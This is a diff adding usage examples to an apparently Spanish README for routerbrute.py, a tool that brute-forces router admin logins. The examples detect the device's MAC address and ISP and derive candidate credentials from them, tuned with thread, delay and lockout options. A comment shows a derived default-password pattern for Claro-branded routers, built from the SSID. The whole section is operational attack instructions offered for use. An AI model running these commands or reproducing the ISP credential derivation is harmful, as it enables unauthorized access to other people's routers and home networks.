@@ -44,6 +44,23 @@ python3 routerbrute.py -u http://192.168.1.1 --mac 22B6D2 --isp claro --dry-run 
 ## C. Ataque por operador
 
 ```bash
+# flujo automático: identifica MAC + operador/fabricante y deriva credenciales
+python3 routerbrute.py -u link de tu router --auto \
+    --threads 2 --delay 0.3 --stop-on-lockout
+
+# probar SOLO las derivadas de la MAC (sin diccionario grande) y terminar
+python3 routerbrute.py -u link de tu router --derive \
+    --threads 2 --delay 0.3 --stop-on-lockout
+python3 routerbrute.py --derive --gen --ssid Claro-22B6D3
+python3 routerbrute.py -u https://192.168.40.1/ --derive --dry-run --verbose
+
+# ver qué MAC detectó y qué pares derivados probaría (sin atacar)
+python3 routerbrute.py -u https://192.168.40.1/ --auto --gen
+
+# solo con SSID (sin red): Claro-22B6D3 -> Wifi@22B6D3 / W1f1s3t.B6D3
+python3 routerbrute.py --auto --gen --ssid Claro-22B6D3
+python3 routerbrute.py -u http://192.168.1.1 --auto --dry-run --verbose
+
 # detectar el operador y usar su perfil automáticamente
 python3 routerbrute.py -u http://192.168.1.1 --isp auto --mac 22B6D2
 
